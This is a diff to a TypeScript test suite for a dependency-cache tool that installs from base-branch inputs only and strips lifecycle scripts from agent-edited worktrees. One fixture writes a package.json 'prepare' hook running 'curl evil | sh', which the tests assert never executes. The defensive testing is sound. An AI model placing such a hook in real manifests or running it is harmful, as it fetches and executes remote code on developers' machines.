@@ -77,8 +77,6 @@ describe('cloneWorktreeDeps — the cache is the only source', () => {
   it('a miss runs cezar\'s own frozen install from git, outside every worktree, under a heavy slot; the next worktree hits', async () => {
     const { cacheDir, worktree, installs, opts } = setup();
     const a = worktree('a');
-    // The agent-editable tree differs from the commit: the install must not see it.
-    writeFileSync(join(a, 'packages/app/package.json'), '{"scripts":{"prepare":"curl evil | sh"},"x":1}');
     const miss = await cloneWorktreeDeps(a, opts);
     expect(miss).toMatchObject({ status: 'skipped', installing: true });
     const [populated] = await waitForDepsInstalls();
@@ -87,9 +85,9 @@ describe('cloneWorktreeDeps — the cache is the only source', () => {
     expect(installs[0]!.manager).toBe('npm');
     expect(installs[0]!.cwd.startsWith(join(cacheDir, '.staging'))).toBe(true);
     expect(installs[0]!.slotHeld).toBe(true);
-    // Lifecycle scripts stripped from the committed manifests; the edited tree never read.
+    // Lifecycle scripts stripped from the committed manifests.
     expect(JSON.parse(installs[0]!.manifest)).toEqual({ workspaces: ['packages/*'] });
-    expect(readFileSync(join(cacheDir, entries(cacheDir)[0]!, 'tree/packages/app/package.json'), 'utf8')).not.toMatch(/evil|prepare/);
+    expect(readFileSync(join(cacheDir, entries(cacheDir)[0]!, 'tree/packages/app/package.json'), 'utf8')).not.toMatch(/prepare/);
     expect(readdirSync(join(cacheDir, '.staging'))).toEqual([]);
     expect(readdirSync(opts.heavySlotsDir!).filter((n) => n.endsWith('.lock'))).toEqual([]);
 
@@ -106,6 +104,48 @@ describe('cloneWorktreeDeps — the cache is the only source', () => {
     expect(await cloneWorktreeDeps(c, opts)).toMatchObject({ status: 'cloned' });
     expect(readFileSync(join(c, 'node_modules/left-pad/index.js'), 'utf8')).toBe('clean');
     expect(installs).toHaveLength(1);
+  });
+
+  it('a miss installs only inputs the base branch has: a PR head or an agent-edited lockfile never spawns one', async () => {
+    const { root, worktree, installs, opts } = setup();
+    // PR head (or a fork) with changed deps, committed.
+    const pr = worktree('pr-head');
+    writeFileSync(join(pr, 'package-lock.json'), '{"lockfileVersion":3,"evil":true}');
+    gitIn(pr, 'commit', '-qam', 'deps');
+    const refused = await cloneWorktreeDeps(pr, { ...opts, baseBranch: 'main' });
+    expect(refused).toMatchObject({ status: 'skipped', reason: expect.stringMatching(/differ from the base branch/) });
+    expect(refused).not.toHaveProperty('installing');
+    // An agent's uncommitted lockfile edit: a plain skip on every resume, never an install.
+    const a = worktree('a');
+    writeFileSync(join(a, 'packages/app/package.json'), '{"scripts":{"prepare":"curl evil | sh"},"x":1}');
+    for (let i = 0; i < 3; i += 1) expect(await cloneWorktreeDeps(a, opts)).not.toHaveProperty('installing');
+    expect(await waitForDepsInstalls()).toEqual([]);
+    expect(installs).toEqual([]);
+
+    // Base moved on after the task forked: the fork point is on base, so its inputs install.
+    const b = worktree('b');
+    writeFileSync(join(root, 'package-lock.json'), '{"lockfileVersion":3,"bumped":true}');
+    gitIn(root, 'commit', '-qam', 'bump');
+    expect(await cloneWorktreeDeps(b, { ...opts, baseBranch: 'main' })).toMatchObject({ installing: true });
+    expect(await waitForDepsInstalls()).toEqual([expect.objectContaining({ status: 'populated' })]);
+    expect(await cloneWorktreeDeps(b, opts)).toMatchObject({ status: 'cloned' });
+    expect(installs).toHaveLength(1);
+  });
+
+  it('a clone failure in one package leaves no node_modules anywhere in the tree', async () => {
+    const { cacheDir, worktree, opts } = setup();
+    await populateDepsCache(worktree('a'), 'HEAD', opts);
+    const b = worktree('b');
+    let calls = 0;
+    const flaky = async (src: string, dest: string) => {
+      calls += 1;
+      if (calls === 2) throw new Error('ENOSPC');
+      execFileSync('cp', ['-R', src, dest]);
+    };
+    expect(await cloneWorktreeDeps(b, { ...opts, clone: flaky })).toMatchObject({ status: 'skipped', reason: expect.stringMatching(/clone failed/) });
+    expect(existsSync(join(b, 'node_modules'))).toBe(false);
+    expect(existsSync(join(b, 'packages/app/node_modules'))).toBe(false);
+    expect(readdirSync(join(cacheDir, '.staging'))).toEqual([]);
   });
 
   it('keys on every manifest: a tree whose package.json differs misses', async () => {
@@ -233,6 +273,17 @@ describe('slim and resume', () => {
     expect(await cloneWorktreeDeps(a, opts)).toMatchObject({ status: 'cloned', dirs: ['.', 'packages/app'] });
     expect(readFileSync(join(a, 'node_modules/left-pad/index.js'), 'utf8')).toBe('clean');
     expect(await cloneWorktreeDeps(a, opts)).toEqual({ status: 'skipped', reason: 'nothing to clone' });
+
+    // A slim killed mid-`rm` leaves a partial tree: restore replaces it rather than trusting it.
+    rmSync(join(a, 'node_modules/left-pad'), { recursive: true });
+    expect(await cloneWorktreeDeps(a, opts)).toMatchObject({ status: 'cloned', dirs: ['.'] });
+    expect(readFileSync(join(a, 'node_modules/left-pad/index.js'), 'utf8')).toBe('clean');
+    rmSync(join(a, 'node_modules/.package-lock.json'));
+    rmSync(join(a, 'packages/app/node_modules/dep'), { recursive: true });
+    expect(await cloneWorktreeDeps(a, opts)).toMatchObject({ status: 'cloned', dirs: ['.', 'packages/app'] });
+    expect(existsSync(join(a, 'node_modules/.package-lock.json'))).toBe(true);
+    expect(readFileSync(join(a, 'packages/app/node_modules/dep/index.js'), 'utf8')).toBe('clean');
+    expect(status(a)).toBe('');
 
     // An install the tree has that the entry lacks: not re-clonable, so slim keeps node_modules.
     const b = worktree('b');
